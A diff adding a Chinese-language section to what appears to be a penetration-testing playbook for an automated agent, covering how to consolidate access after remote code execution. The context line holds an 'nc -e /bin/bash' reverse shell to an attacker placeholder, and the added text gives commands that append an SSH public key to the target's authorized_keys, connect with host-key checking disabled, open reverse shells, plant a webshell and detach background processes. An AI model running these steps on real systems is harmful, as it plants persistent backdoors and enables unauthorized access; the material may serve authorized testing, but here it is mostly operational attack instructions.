@@ -267,4 +267,39 @@ nc -e /bin/bash <ATTACKER_IP> <LPORT>
 ### 3. 验证判据 (Oracle)
 - 本地监听端口接收到连接，执行 `whoami` 或 `id` 获得有效命令行回显。
 
+---
+
+## RCE 落地后通道巩固与低延迟交互 (Channel Consolidation) <a id="channel-consolidation"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景
+- 已通过 RCE 脚本（如网络套接字多次菜单交互、复杂的 Web 反序列化/多步注入等）取得主机单次命令执行能力；
+- 每次通过原利用脚本发命令需要数秒至数十秒，后续需进行大量主机信息收集与提权排查，急需降低命令执行延迟，防止超时中断。
+
+### 2. 标准作业流 (SOP)
+1. **优先 SSH 公钥注入 (若目标 22 端口开放)**：
+   测试端先准备专用密钥：
+   ```bash
+   [ -f ~/.ssh/id_ed25519 ] || ssh-keygen -t ed25519 -N "" -f ~/.ssh/id_ed25519
+   PUBKEY=$(cat ~/.ssh/id_ed25519.pub)
+   ```
+   通过现有 RCE 单次执行植入命令：
+   ```bash
+   mkdir -p ~/.ssh && chmod 700 ~/.ssh && echo "$PUBKEY" >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys
+   ```
+   测试免密直连与提权基线：
+   ```bash
+   ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 -i ~/.ssh/id_ed25519 <USER>@<TARGET_HOST> "id"
+   ```
+   直连成功后，立即调用 `aegis_record_credential` 登记该 SSH 私钥与连接命令，后续所有命令执行全面切换为 `ssh` 原生直连。
+2. **备选方案：极简反弹 Shell / 稳定交互中转**：
+   若未开放 SSH 端口或防火墙阻断：
+   - 出网正常时：在测试端使用 `nc -lvnp <PORT>` 监听，由目标触发一次性反弹 Shell；
+   - 出网受限但 Web 目录可写时：写入极简单行 Webshell（仅用于受控执行，需防范公网暴露）。
+
+### 3. 作业红线
+- **严禁循环调用高延迟脚本**：严禁在后续任务中为了写小文件或排查环境，连续执行 20 至 30 次高耗时（>5s/次）的前置利用脚本；
+- **后台进程管道卫生 (`setsid` 脱离)**：通过 `popen` / Web RCE 拉起端口转发器或后台守护进程时，**严禁直接写 `cmd &`**（会继承父进程 stdout 管道把原服务卡死），必须使用 `setsid <cmd> </dev/null >/tmp/bg.log 2>&1 &` 彻底断流，并在拉起后立即回验原入口是否存活；
+- 写入公钥前确保操作无损（使用 `>>` 追加，严禁 `>` 覆盖）。
+
 
